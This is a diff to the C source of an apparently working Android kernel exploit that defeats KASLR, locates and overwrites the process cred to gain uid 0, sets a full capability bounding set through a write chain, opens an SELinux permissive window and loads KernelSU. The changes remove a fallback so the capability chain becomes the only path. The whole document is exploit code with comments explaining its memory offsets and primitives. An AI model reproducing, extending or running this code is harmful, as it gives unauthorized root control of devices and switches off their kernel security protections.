@@ -6,7 +6,8 @@
  *   calibrate   tracefs timer burst            -> KASLR slide
  *   discover    fork+exec child                -> cred + task_struct
  *   vr          task+0x00, task+0x28, tp+0x40  -> clear vr.ko tags
- *   cred        cred+0x04 .. +0x1c             -> real uid 0
+ *   cred        cred+0x04 .. +0x24             -> real uid 0, securebits 0
+ *   caps        EV_PWR chain + zero effective  -> full bounding set
  *   selinux     selinux_state-7                -> permissive window
  *   ksud        child runs ksu_stage.sh        -> kernel module live
  *
@@ -229,8 +230,8 @@ static int child_wait(void)
             close(enforce);
         }
     }
-    /* The staged script loads the prepared fd itself, inside the permissive
-     * window it also closes; nothing to do here. */
+    /* The staged script runs the manager's own ksud late-load inside the
+     * permissive window it also closes; nothing to do here. */
     return ksu_late_load() == 0 ? 0 : 4;
 }
 static int mode_run(void)
@@ -251,31 +252,6 @@ static int mode_run(void)
         return 1;
     }
     /*
-     * Extract the module here, while we are still uid 2000 and own
-     * /data/local/tmp (0771 shell:shell).  The uid-0 child cannot create files
-     * there -- it has no DAC_OVERRIDE -- which is why `ksud late-load` failed
-     * silently.  This process can.
-     */
-    {
-        char ksud[256] = "";
-        FILE *f = fopen("/data/local/tmp/ksud_path", "r");
-
-        if (f) {
-            if (fgets(ksud, sizeof(ksud), f))
-                ksud[strcspn(ksud, "\r\n")] = 0;
-            fclose(f);
-        }
-        if (!ksud[0]) {
-            wlog("[!] ksu: ksud_path unreadable\n");
-            return 1;
-        }
-        if (ksu_extract_module(ksud) != 0) {
-            wlog("[!] ksu: module extract failed; cannot load KernelSU\n");
-            ksu_cleanup();
-            return 1;
-        }
-    }
-    /*
      * Order matters: the ring must be big enough and the kmem events must be
      * on before calibration, because calibration reads the timer call site out
      * of that same ring.  timer-native enables events before calibrating for
@@ -294,20 +270,6 @@ static int mode_run(void)
         return 1;
     }
 
-    /* Prepare the module now that the slide is known: read, bind, memfd.
-     * The fd is passed to the child, which only calls finit_module. */
-    /* Prepare every vermagic variant: the child tries them in order and stops
-     * at the first the kernel accepts. */
-    for (int v = 0; v < VERMAGIC_VARIANTS; v++) {
-        if (ksu_prepare_module(g_slide, v) != 0) {
-            wlog("[!] ksu: variant %d not staged\n", v);
-            break;
-        }
-    }
-    /* The parent only stages images; it never calls finit_module.  Drop the
-     * 700 KB bound copy before the long part of the run. */
-    ksu_release();
-
     if (discover_cred(g_cpu, g_raw, g_raw_cap, &child, &go_w, &st_r, &cred, &task) != 0) {
         wlog("[!] cred discovery failed\n");
         goto out;
@@ -324,24 +286,23 @@ static int mode_run(void)
     (void)patch_cred(cred, g_spray);
 
     /*
-     * Capability endgame.
+     * Capability endgame: the EV_PWR chain is the only path.
      *
      * The fixed 8-byte word can only produce 0x000e000500c0, which lacks
      * CAP_SYS_ADMIN (setns, kptr_restrict) and CAP_DAC_OVERRIDE
-     * (/data/local/tmp 0771).  patch_caps_limited() is therefore only the
-     * fallback.  The EV_PWR chain overwrites cap_bset with 0x01ffffffffff;
-     * the zero store at cap_effective (0x38..0x3f) removes the two high
-     * bytes the unaligned bset store leaves in effective, so the next
-     * execve() rebuilds permitted/effective exactly from the full bset.
+     * (/data/local/tmp 0771).  The chain writes cap_bset =
+     * 0x01ffffffffff; the zero store at cap_effective removes the two high
+     * bytes the unaligned bset store leaves there, so execve() rebuilds
+     * permitted/effective exactly from the full bset.
      */
-    (void)patch_caps_limited(cred, g_spray);
-    if (chain_set_bset(cred, g_slide, g_spray) == 0) {
-        (void)write_store_retry(cred + CRED_CAP_EFFECTIVE, 1, g_spray,
-                                "cap.eff.zero");
-        wlog("[+] chain: full cap_bset staged; effective cleared\n");
-    } else {
-        wlog("[!] chain: full cap_bset failed; limited-cap fallback\n");
+    if (chain_set_bset(cred, g_slide, g_spray) != 0) {
+        wlog("[!] chain: full cap_bset failed; aborting\n");
+        goto out;
     }
+    if (write_store_retry(cred + CRED_CAP_EFFECTIVE, 1, g_spray,
+                          "cap.eff.zero") != 0)
+        wlog("[!] chain: effective zero missed; exec still rebuilds caps\n");
+    wlog("[+] chain: full cap_bset staged\n");
 
     /*
      * Split responsibilities: this process holds the write primitive, so it
@@ -482,9 +443,8 @@ out:
         kill(child, SIGKILL);
         waitpid(child, NULL, 0);
     }
-    /* Remove the extracted and staged module images and the stage script.  The
-     * child has already exited, so nothing is still reading them; the installed
-     * /data/adb/ksud is deliberately left alone. */
+    /* Remove the stage script.  The child has already exited, so nothing is
+     * still reading it; the installed /data/adb/ksud is left alone. */
     ksu_cleanup();
     ring_restore();
     return rc;
@@ -529,13 +489,6 @@ int main(int argc, char **argv)
         wlog("wacom profile %s\n", TARGET_PROFILE);
         return 0;
     }
-    /*
-     * Called from ksu_stage.sh while SELinux is permissive.  Opens the staged,
-     * symbol-bound, vermagic-corrected image and loads it.
-     */
-    if (!strcmp(mode, "loadko"))
-        return ksu_load_module() == 0 ? 0 : 1;
-
     g_raw_cap = 48u << 20;
     g_raw = malloc(g_raw_cap);
     if (!g_raw) {
